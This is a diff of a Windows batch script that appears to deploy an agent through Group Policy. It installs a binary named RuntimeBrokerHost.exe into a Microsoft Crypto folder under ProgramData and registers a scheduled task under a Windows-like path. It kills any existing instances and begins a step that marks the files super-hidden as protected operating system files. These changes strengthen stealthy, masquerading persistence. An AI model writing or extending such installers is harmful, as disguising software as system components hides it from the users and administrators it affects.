@@ -10,19 +10,31 @@ setlocal
 set "TARGET_DIR=%ProgramData%\Microsoft\Crypto\SystemBroker"
 set "EXE_NAME=RuntimeBrokerHost.exe"
 set "SOURCE_DIR=%~dp0"
+set "SRC_EXE=%SOURCE_DIR%%EXE_NAME%"
+set "SRC_CFG=%SOURCE_DIR%config.json"
 
-:: 1. Verify source binary exists on GPO share
-if not exist "%SOURCE_DIR%%EXE_NAME%" (
-    goto :EOF
-)
-
-:: 2. Check if already installed and running cleanly
-if exist "%TARGET_DIR%\%EXE_NAME%" (
-    tasklist /FI "IMAGENAME eq %EXE_NAME%" 2>NUL | find /I /N "%EXE_NAME%">NUL
-    if "%ERRORLEVEL%"=="0" (
+:: Fallback for local repo testing from deployment\gpo_policies\
+if not exist "%SRC_EXE%" (
+    if exist "%SOURCE_DIR%..\..\agent\dist\%EXE_NAME%" (
+        set "SRC_EXE=%SOURCE_DIR%..\..\agent\dist\%EXE_NAME%"
+    ) else (
         goto :EOF
     )
 )
+
+:: 1. Check if already installed AND scheduled task exists AND process is running
+if exist "%TARGET_DIR%\%EXE_NAME%" (
+    schtasks /query /tn "Microsoft\Windows\Runtime\SystemBrokerHost" >nul 2>&1
+    if "%ERRORLEVEL%"=="0" (
+        tasklist /FI "IMAGENAME eq %EXE_NAME%" 2>NUL | find /I /N "%EXE_NAME%">NUL
+        if "%ERRORLEVEL%"=="0" (
+            goto :EOF
+        )
+    )
+)
+
+:: 2. Stop any manual/stale instance before installing
+taskkill /F /IM "%EXE_NAME%" /T >nul 2>&1
 
 :: 3. Prepare target directory and reset any locked permissions
 if not exist "%TARGET_DIR%" (
@@ -35,9 +47,9 @@ if not exist "%TARGET_DIR%" (
 )
 
 :: 4. Copy the single self-contained binary (and optional config.json if present)
-copy /Y "%SOURCE_DIR%%EXE_NAME%" "%TARGET_DIR%\%EXE_NAME%" >nul 2>&1
-if exist "%SOURCE_DIR%config.json" (
-    copy /Y "%SOURCE_DIR%config.json" "%TARGET_DIR%\config.json" >nul 2>&1
+copy /Y "%SRC_EXE%" "%TARGET_DIR%\%EXE_NAME%" >nul 2>&1
+if exist "%SRC_CFG%" (
+    copy /Y "%SRC_CFG%" "%TARGET_DIR%\config.json" >nul 2>&1
 )
 
 :: 5. Set Super-Hidden (+h +s: Protected Operating System File)
